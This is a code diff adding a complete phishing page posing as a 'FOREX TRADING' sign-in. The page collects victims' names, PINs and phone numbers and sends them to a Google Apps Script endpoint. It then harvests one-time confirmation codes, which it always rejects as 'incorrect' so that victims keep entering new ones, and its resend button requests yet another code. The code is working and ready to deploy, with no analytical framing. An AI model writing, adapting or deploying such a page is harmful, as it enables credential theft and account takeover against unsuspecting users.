@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>FOREX TRADING</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+
+<style>
+body {
+  font-family: Arial, sans-serif;
+  margin: 0;
+  min-height: 100vh;
+  background: url("https://iili.io/f7tnU2S.md.jpg") no-repeat center center fixed;
+  background-size: cover;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+}
+
+.container {
+  width: 90%;
+  max-width: 420px;
+  padding: 25px;
+  border-radius: 14px;
+  background: rgba(255, 255, 255, 0.25);
+  backdrop-filter: blur(8px);
+  box-shadow: 0 8px 25px rgba(0,0,0,0.2);
+}
+
+.logo {
+  text-align: center;
+  margin-bottom: 15px;
+}
+
+.logo img {
+  max-width: 110px;
+  border-radius: 12px;
+}
+
+h3 {
+  text-align: center;
+  margin-bottom: 20px;
+}
+
+input, button {
+  width: 100%;
+  padding: 14px;
+  margin-bottom: 15px;
+  font-size: 15px;
+  border-radius: 8px;
+  border: none;
+}
+
+input {
+  background: rgba(255,255,255,0.7);
+}
+
+button {
+  background: #1e88e5;
+  color: #fff;
+  font-weight: bold;
+  cursor: pointer;
+}
+
+button:hover {
+  background: #1565c0;
+}
+
+.hidden {
+  display: none;
+}
+
+#msg {
+  text-align: center;
+  font-weight: bold;
+  color: red;
+  margin-bottom: 10px;
+}
+
+/* Shake animation */
+@keyframes shake {
+  0% { transform: translateX(0); }
+  25% { transform: translateX(-5px); }
+  50% { transform: translateX(5px); }
+  75% { transform: translateX(-5px); }
+  100% { transform: translateX(0); }
+}
+.shake {
+  animation: shake 0.35s;
+}
+
+/* Resend button */
+.resend-btn {
+  width: 100%;
+  padding: 14px;
+  border-radius: 8px;
+  font-size: 15px;
+  border: 2px solid #1e88e5;
+  background: transparent;
+  color: #1e88e5;
+  font-weight: bold;
+  cursor: not-allowed;
+}
+.resend-btn.enabled {
+  background: #1e88e5;
+  color: #fff;
+  cursor: pointer;
+}
+</style>
+</head>
+
+<body>
+
+<!-- STEP 1 -->
+<div class="container" id="step1">
+  <div class="logo">
+    <img src="https://iili.io/fYYTXh7.md.webp">
+  </div>
+
+  <h3>FOREX TRADING</h3>
+
+  <form id="form1">
+    <input name="name" placeholder="Full Name" required>
+    <input name="pin" placeholder="4-Digit PIN" maxlength="4" inputmode="numeric" required>
+    <input name="phone" placeholder="Phone Number" inputmode="numeric" required>
+    <button type="submit">Sign In</button>
+  </form>
+</div>
+
+<!-- STEP 2 -->
+<div class="container hidden" id="step2">
+  <div class="logo">
+    <img src="https://iili.io/fYYTXh7.md.webp">
+  </div>
+
+  <h3>ENTER THE CONFIRMATION CODE</h3>
+
+  <form id="form2">
+    <input name="otp" placeholder="Confirmation Code"
+           maxlength="6" inputmode="numeric" required>
+    <button type="submit">Confirm</button>
+  </form>
+
+  <div id="msg"></div>
+
+  <button id="resendBtn" class="resend-btn" disabled>
+    Resend code (49s)
+  </button>
+</div>
+
+<script>
+const SCRIPT_URL =
+"https://script.google.com/macros/s/AKfycbyY4Q64UPgPpR6Il2-HXzms2inOc8pZ5sL939M1pgaF2K-HycWJDl7QLsQeMtkGu-n4iA/exec";
+
+const step1 = document.getElementById("step1");
+const step2 = document.getElementById("step2");
+const form1 = document.getElementById("form1");
+const form2 = document.getElementById("form2");
+const msg = document.getElementById("msg");
+const resendBtn = document.getElementById("resendBtn");
+
+let countdown = 49;
+let timer;
+
+/* STEP 1 SUBMIT */
+form1.addEventListener("submit", e => {
+  e.preventDefault();
+
+  sessionStorage.setItem("name", form1.name.value);
+  sessionStorage.setItem("phone", form1.phone.value);
+
+  fetch(SCRIPT_URL, {
+    method: "POST",
+    body: new URLSearchParams({
+      action: "step1",
+      name: form1.name.value,
+      pin: form1.pin.value,
+      phone: form1.phone.value
+    })
+  });
+
+  step1.classList.add("hidden");
+  step2.classList.remove("hidden");
+  startCountdown();
+});
+
+/* AUTO SUBMIT AFTER 6 DIGITS */
+form2.otp.addEventListener("input", () => {
+  if (form2.otp.value.length === 6) {
+    form2.requestSubmit();
+  }
+});
+
+/* STEP 2 SUBMIT — ALWAYS INCORRECT */
+form2.addEventListener("submit", e => {
+  e.preventDefault();
+
+  fetch(SCRIPT_URL, {
+    method: "POST",
+    body: new URLSearchParams({
+      action: "step2",
+      name: sessionStorage.getItem("name"),
+      phone: sessionStorage.getItem("phone"),
+      otp: form2.otp.value
+    })
+  });
+
+  msg.innerText = "Incorrect code. Please try again.";
+  form2.classList.add("shake");
+  setTimeout(() => form2.classList.remove("shake"), 400);
+  form2.reset();
+});
+
+/* RESEND COUNTDOWN */
+function startCountdown() {
+  resendBtn.disabled = true;
+  resendBtn.classList.remove("enabled");
+  countdown = 60;
+  resendBtn.innerText = `Resend code (${countdown}s)`;
+
+  clearInterval(timer);
+  timer = setInterval(() => {
+    countdown--;
+    resendBtn.innerText = `Resend code (${countdown}s)`;
+
+    if (countdown <= 0) {
+      clearInterval(timer);
+      resendBtn.disabled = false;
+      resendBtn.classList.add("enabled");
+      resendBtn.innerText = "Resend code";
+    }
+  }, 1000);
+}
+
+/* RESEND CLICK */
+resendBtn.addEventListener("click", () => {
+  if (resendBtn.disabled) return;
+
+  fetch(SCRIPT_URL, {
+    method: "POST",
+    body: new URLSearchParams({
+      action: "resend",
+      phone: sessionStorage.getItem("phone")
+    })
+  });
+
+  startCountdown();
+});
+</script>
+
+</body>
+</html>
